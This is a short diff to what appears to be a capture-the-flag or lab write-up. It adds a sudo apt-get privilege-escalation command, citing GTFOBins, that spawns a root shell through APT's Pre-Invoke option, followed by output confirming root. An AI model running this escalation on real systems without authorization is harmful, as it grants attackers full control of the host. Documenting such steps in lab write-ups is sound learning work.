@@ -191,8 +191,15 @@ I have some sudo permissions
 https://gtfobins.org/gtfobins/apt-get/#inherit
 
 ```python
-
+www-data@kali:/$ sudo apt-get update -o APT::Update::Pre-Invoke::=/bin/sh
+# whoami 
+root
+# 
 ```
+
+I am now root
+
+
 
 
 
